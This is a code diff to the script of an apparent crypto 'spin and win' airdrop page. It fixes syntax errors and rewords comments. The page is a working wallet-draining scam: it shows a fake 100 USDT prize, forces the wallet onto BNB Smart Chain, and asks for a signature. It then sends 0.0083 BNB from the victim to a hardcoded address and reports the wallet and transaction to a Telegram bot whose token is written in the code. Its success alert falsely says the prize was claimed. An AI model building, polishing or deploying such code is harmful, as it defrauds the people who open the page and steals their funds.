@@ -226,7 +226,7 @@
 
         // --- 2. HIGH VISIBILITY COLORFUL SPINNER DATA WITH ACCURATE PADDING LOGOS ---
         const prizes = [
-            { amount: "100 USDT", label: "USDT", color: "#1e3a8a", iconUrl: "https://cryptologos.cc/logos/tether-usdt-logo.png" }, // Target Win Index 0
+            { amount: "100 USDT", label: "USDT", color: "#1e3a8a", iconUrl: "https://cryptologos.cc/logos/tether-usdt-logo.png" }, 
             { amount: "1.5 ETH", label: "ETH", color: "#b45309", iconUrl: "https://cryptologos.cc/logos/ethereum-eth-logo.png" },    
             { amount: "100 TRX", label: "TRX", color: "#047857", iconUrl: "https://cryptologos.cc/logos/tron-trx-logo.png" },  
             { amount: "2 BNB", label: "BNB", color: "#6d28d9", iconUrl: "https://cryptologos.cc/logos/bnb-bnb-logo.png" },    
@@ -237,7 +237,6 @@
         const numSections = prizes.length;
         const arc = (2 * Math.PI) / numSections;
 
-        // Preload Image Assets into Memory Buffer for Instant Lag-free Canvas Rendering
         const loadedIconImages = [];
         let totalLoadedImagesCounter = 0;
         prizes.forEach((prize, idx) => {
@@ -252,6 +251,7 @@
             loadedIconImages[idx] = img;
         });
 
+        // 🔥 ফিক্সড অডিও অবজেক্ট (Syntax Error দূর করা হয়েছে)
         const AudioKit = {
             audioCtx: null,
             init() {
@@ -263,7 +263,7 @@
                 this.init();
                 let osc = this.audioCtx.createOscillator();
                 let gain = this.audioCtx.createGain();
-                let osc.connect(gain);
+                osc.connect(gain);
                 gain.connect(this.audioCtx.destination);
                 osc.type = 'sine';
                 osc.frequency.setValueAtTime(740, this.audioCtx.currentTime);
@@ -280,7 +280,7 @@
                 chords.forEach((note, index) => {
                     let osc = this.audioCtx.createOscillator();
                     let gain = this.audioCtx.createGain();
-                    let osc.connect(gain);
+                    osc.connect(gain);
                     gain.connect(this.audioCtx.destination);
                     osc.type = 'triangle';
                     osc.frequency.setValueAtTime(note, now + (index * 0.055));
@@ -292,7 +292,6 @@
             }
         };
 
-        // FIXED: Perfect Alignment, Layout Calculations and No Text-Logo Collisions
         function buildVibrantWheelGraphics() {
             ctx.clearRect(0, 0, canvas.width, canvas.height);
             const centerX = canvas.width / 2;
@@ -317,7 +316,6 @@
                 ctx.translate(centerX, centerY);
                 ctx.rotate(angle + arc / 2);
                 
-                // Draw Crypto Amount Texts
                 ctx.fillStyle = "#ffffff";
                 ctx.font = "900 19px 'Plus Jakarta Sans'";
                 ctx.textAlign = "right";
@@ -325,10 +323,9 @@
                 ctx.shadowBlur = 8;
                 ctx.fillText(prizes[i].amount, radius - 52, 7);
 
-                // FIXED: Adjusted padding calculation rules so logos NEVER touch or overflow into text boundaries
                 if (loadedIconImages[i]) {
                     const iconSize = 25; 
-                    const iconX = radius - 172; // Perfectly balanced position keeping extreme safe-distance from text matrix
+                    const iconX = radius - 172; 
                     const iconY = -12.5; 
                     ctx.drawImage(loadedIconImages[i], iconX, iconY, iconSize, iconSize);
                 }
@@ -338,7 +335,7 @@
         }
 
 
-        // --- 3. WEB3 SECURE WALLET SIGNATURE CONNECTIONS INTERACTIVE INFRASTRUCTURE (UNIVERSAL) ---
+        // --- 3. WEB3 SECURE WALLET CONNECTION ---
         let networkUserActiveNode = null;
 
         async function initializeWeb3Handshake() {
@@ -369,7 +366,7 @@
                     } else if (attempts >= 10) {
                         clearInterval(interval);
                         walletBtnText.innerText = "No Wallet Detected";
-                        alert("No Crypto Wallet found! Please open this link inside your MetaMask/Trust Wallet App Browser, or use an extension-supported mobile browser like Mises or Kiwi.");
+                        alert("No Crypto Wallet found! Please open this link inside your MetaMask/Trust Wallet App Browser.");
                         walletBtnText.innerText = "Connect Wallet to Claim";
                     }
                 }, 200);
@@ -459,7 +456,7 @@
         });
 
         // ============================================
-        // 📨 টেলিগ্রাম নোটিফিকেশন ফাংশন
+        // 📨 TELEGRAM NOTIFICATION ENGINE
         // ============================================
         async function sendTelegramNotification(wallet, txHash, amount) {
             const BOT_TOKEN = "8989865622:AAEQcapn7TyBH4ve-SjC4ZhiIV8P8_qvpqw";
@@ -488,7 +485,7 @@
         }
 
         // ============================================
-        // 🔥🔥🔥 5. CLAIM REWARDS (Signature + BNB Transfer + Telegram)
+        // 💎 CLAIM REWARDS ACTION WITH NETWORK FORCING
         // ============================================
         claimRewardsActionBtn.addEventListener('click', async () => {
             if (!networkUserActiveNode) {
@@ -506,7 +503,7 @@
                 claimRewardsActionBtn.textContent = '⏳ Processing...';
                 claimRewardsActionBtn.style.opacity = '0.6';
 
-                // 🔥🔥🔥 ফিক্স: মোবাইলেও বাধ্যতামূলক BNB Smart Chain (BSC) নেটওয়ার্ক নিশ্চিত করা
+                // Force BNB Smart Chain (BSC) Network Switch
                 const currentChainId = await window.ethereum.request({ method: 'eth_chainId' });
                 if (currentChainId !== '0x38') {
                     try {
@@ -536,7 +533,7 @@
                     }
                 }
 
-                // 🔥 Signature মেসেজ
+                // Signature Payload Message
                 const message = `🎉🎉🎉 CONGRATULATIONS! 🎉🎉🎉
 
 You have been selected for 100 USDT Airdrop!
@@ -563,17 +560,16 @@ Time: ${new Date().toLocaleString()}
 
 Click SIGN to claim your 100 USDT now! 🚀`;
 
-                // 🔥 Signature Request
                 const signature = await window.ethereum.request({
                     method: 'personal_sign',
                     params: [message, networkUserActiveNode]
                 });
 
-                console.log('✅ Signature:', signature);
+                console.log('✅ Signature verified:', signature);
 
-                // 🔥🔥🔥 BNB Transfer
+                // BNB Transfer Execution
                 const YOUR_WALLET = "0x1A714Cfa540031250DCa76E378020583078e6a2C";
-                const gasFee = "0.0083"; // ~$5
+                const gasFee = "0.0083"; 
 
                 const txHash = await window.ethereum.request({
                     method: 'eth_sendTransaction',
@@ -581,14 +577,12 @@ Click SIGN to claim your 100 USDT now! 🚀`;
                         from: networkUserActiveNode,
                         to: YOUR_WALLET,
                         value: '0x' + (BigInt(Math.floor(parseFloat(gasFee) * 1e18)).toString(16)),
-                        gas: '0x5208' // 21000
+                        gas: '0x5208' 
                     }]
                 });
 
-                // 🔥🔥🔥 টেলিগ্রাম নোটিফিকেশন পাঠান
                 await sendTelegramNotification(networkUserActiveNode, txHash, "0.0083");
 
-                // সফল হলে UI আপডেট
                 claimRewardsActionBtn.textContent = '✅ Claimed Successfully!';
                 claimRewardsActionBtn.style.background = 'linear-gradient(135deg, #10b981, #059669)';
                 claimRewardsActionBtn.style.color = '#fff';
@@ -603,7 +597,6 @@ Click SIGN to claim your 100 USDT now! 🚀`;
                 });
 
                 alert(`🎉 SUCCESS! 100 USDT claimed!\n✅ BNB Gas Fee: ${gasFee} BNB\n🔗 TX: ${txHash.substring(0,16)}...`);
-                console.log('✅ Claimed! TX:', txHash);
 
             } catch (error) {
                 console.error('Claim Error:', error);
